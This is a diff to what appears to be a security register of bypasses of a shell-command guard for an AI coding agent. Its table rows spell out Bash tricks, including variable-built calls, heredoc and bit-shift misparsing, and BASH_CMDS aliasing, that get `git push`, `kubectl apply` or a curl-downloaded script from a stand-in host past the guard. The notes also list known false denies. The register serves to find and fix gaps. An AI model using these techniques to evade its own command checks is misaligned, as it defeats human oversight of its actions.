@@ -70,7 +70,6 @@ over `*.yaml`); their adversarial counterpart is a crafted file.
 | `x='b[$(git push origin HEAD)]'`, then `echo $((x))`, `a[x]=1`, `y=${c[$x]}` or `declare -i n; n+=$x` | Bash | the push, by the same evaluation; all but the last allowed before the slice too, and `n=$x` was | 2026-12-27 (array assignment slice) | wall, identity |
 | `a=$x $(printf 'git push')` | Bash | `git push`: a substitution after a plain assignment is not seen as the program; the array form is refused (ip-514) | 2026-12-27 (array assignment slice) | wall, identity |
 | `declare -n r=BASH_CMDS; r[foo]=$x; foo push` | Bash | the program in `$x`: an element of `BASH_CMDS` set through another name; by its own name it is refused (ip-507). The same with a literal path was allowed before the slice | 2026-12-27 (array assignment slice) | wall, identity |
-| `b[1<<k]=1` or `((i=(1)<<k))`, then `p=git` and `$p push` on the next lines; `cat <<E'O'F` closed by `EOF`, then the same | Bash | the lines after it: a bit shift by a variable is read as a heredoc, and a heredoc whose delimiter is quoted in part is not seen to close. A literal `git push` after the shift is still refused. Older than the slice that found it | 2026-12-27 (array assignment slice) | wall, identity |
 
 ## 4. Database statements the guard does not see
 
@@ -104,6 +103,7 @@ over `*.yaml`); their adversarial counterpart is a crafted file.
 | a data-extension file written now and run by its toolchain: `dotnet run app.cs`, `go run`, `cargo run`, a `.csproj` or `.props` with an `Exec` target then built | PowerShell, Bash | the file's code; the same class as a file the Write tool writes | 2026-12-17 (Task 5c) | identity, egress |
 | a document written with a here-string, renamed to a script by a later command and run | PowerShell | the body | 2026-12-17 (Task 5c ruling) | identity, egress |
 | `bash <<'EOF'` (newline) `k=kubectl; $k apply -f y.yaml` (newline) `EOF`: a heredoc fed to a shell, its call built from a variable | Bash | `kubectl apply -f y.yaml` (allowed on master and on this branch; a literal call in the body is read) | 2026-12-17 (final review fix wave, mutation 6) | identity, egress |
+| `cat <<EOF` (newline) `$(p=git; $p push origin HEAD)` (newline) `EOF`, and the same lines written by `cat > r.sh <<'EOF'` then run with `bash r.sh` | Bash | the push: a call built from a variable is not read in a heredoc's body. Allowed on v0.4.0 too | 2026-12-28 (heredoc slice) | wall, identity |
 | a script with no script extension whose first 8 KB hold a NUL byte (`#!/bin/sh`, `git push origin main`, then a NUL), run as `bash ./tool` | Bash | the script (it is taken for a binary and not read; a `.sh`, `.ps1`, `.cmd` or `.bat` file is read whatever it holds) | 2026-12-18 (v0.3.1 gate, run at `961bc8a`: binaries a command runs were read as scripts) | wall, identity |
 | `curl -o b.ps1 https://example.invalid/x; pwsh -Command "x` (newline) `. ./b.ps1"`: a shell text that runs a downloaded file from its second line | Bash | the downloaded script | 2026-12-18 (found in the gate round 2 probes; it passes on `e225359` too) | identity, egress |
 
@@ -259,6 +259,14 @@ the global `terroir kill` (read in the code, not run).
   control-file pattern also reads `terroir/data/control.json` in any folder, a Project's included. A
   fix would read the name only where the product is the program run, and flips those pins on
   purpose.
+- A false deny, not a bypass (2026-12-28, the heredoc slice), left as it was: a heredoc whose delimiter does
+  not start with a name (`<<\EOF`, `<<12`) or whose opening quotes hold more than a name (`<<'E x'`, `<<'END-OF'`) has its
+  body read as commands, so a `$x` opening a line of it is refused as a program. Taking that body as data would let
+  `bash <<\EOF` through with a program held in a variable, as `bash <<'EOF'` is (section 6): that gap comes first.
+- The commit message rule has a heredoc pattern of its own (`CommitAnalysis.Heredoc`; 2026-12-28, the review of the
+  heredoc slice), with the two faults that slice fixed in the parser: after `n=$((1 << bits))`, or after
+  `cat <<END-OF` ... `END-OF`, the message of a `git commit` on the next line is not checked for an em dash or a
+  signature. `ClaimsAnalysis` has the same pattern, read and not probed. Older than the slice.
 - False denies, not bypasses (2026-12-27, the array assignment slice), left as they were: an array list
   opening on a substitution (`a+=("$(date)")`, `a=($(ls))`) is read as a subshell whose program a
   substitution builds; a list written over several lines (`files=(`, then `"$a"` on a line of its own) is
